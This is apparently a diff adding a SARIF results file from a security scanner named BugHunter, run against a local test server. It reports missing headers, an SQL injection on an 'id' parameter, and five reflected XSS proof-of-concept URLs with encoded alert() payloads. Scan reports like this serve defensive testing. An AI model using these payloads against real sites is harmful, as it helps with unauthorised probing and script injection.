@@ -1,0 +1,119 @@
+{
+  "version": "2.1.0",
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "BugHunter",
+          "version": "0.3.0",
+          "informationUri": "https://github.com/Jeje00477/BugHunter",
+          "rules": [
+            {
+              "id": "missing-security-headers",
+              "name": "Missing security headers",
+              "shortDescription": {
+                "text": "Missing security headers"
+              },
+              "properties": {
+                "security-severity": "2.0"
+              }
+            },
+            {
+              "id": "reflected-xss-dalfox",
+              "name": "Reflected XSS (dalfox)",
+              "shortDescription": {
+                "text": "Reflected XSS (dalfox)"
+              },
+              "properties": {
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "sql-injection-sqlmap",
+              "name": "SQL injection (sqlmap)",
+              "shortDescription": {
+                "text": "SQL injection (sqlmap)"
+              },
+              "properties": {
+                "security-severity": "8.0"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "missing-security-headers",
+          "level": "note",
+          "message": {
+            "text": "Missing security headers \u2014 CSP (reduces XSS impact); HSTS (forces HTTPS); clickjacking protection; MIME-sniff protection"
+          },
+          "properties": {
+            "severity": "low"
+          }
+        },
+        {
+          "ruleId": "reflected-xss-dalfox",
+          "level": "error",
+          "message": {
+            "text": "Reflected XSS (dalfox) \u2014 [POC][R][GET][inHTML-URL] http://127.0.0.1:8899/search?q=hi%3E%3Csvg%3E%3Cuse+href%3Ddata%3Aimage%2Fsvg%2Bxml%2C%3Csvg+id%3D%27x%27+xmlns%3D%27http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%27+onload%3D%27alert%281%29%27%3E%3C%2Fsvg%3E%23x%3E"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        },
+        {
+          "ruleId": "reflected-xss-dalfox",
+          "level": "error",
+          "message": {
+            "text": "Reflected XSS (dalfox) \u2014 [POC][V][GET][inHTML-URL] http://127.0.0.1:8899/search?q=hi%22%3E%3CIMG+SRC%3Dx+onsearch%3D%22alert%28String.fromCharCode%2888%2C83%2C83%29%29%22+class%3Ddalfox%3E"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        },
+        {
+          "ruleId": "reflected-xss-dalfox",
+          "level": "error",
+          "message": {
+            "text": "Reflected XSS (dalfox) \u2014 [POC][V][GET][headless] http://127.0.0.1:8899/search?q=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        },
+        {
+          "ruleId": "reflected-xss-dalfox",
+          "level": "error",
+          "message": {
+            "text": "Reflected XSS (dalfox) \u2014 [POC][V][GET][headless] http://127.0.0.1:8899/search?q=%3Balert%281%29%3B"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        },
+        {
+          "ruleId": "reflected-xss-dalfox",
+          "level": "error",
+          "message": {
+            "text": "Reflected XSS (dalfox) \u2014 [POC][V][GET][headless] http://127.0.0.1:8899/search?q=javascript%3Aalert%281%29"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        },
+        {
+          "ruleId": "sql-injection-sqlmap",
+          "level": "error",
+          "message": {
+            "text": "SQL injection (sqlmap) \u2014 Parameter: id (GET)"
+          },
+          "properties": {
+            "severity": "high"
+          }
+        }
+      ]
+    }
+  ]
+}
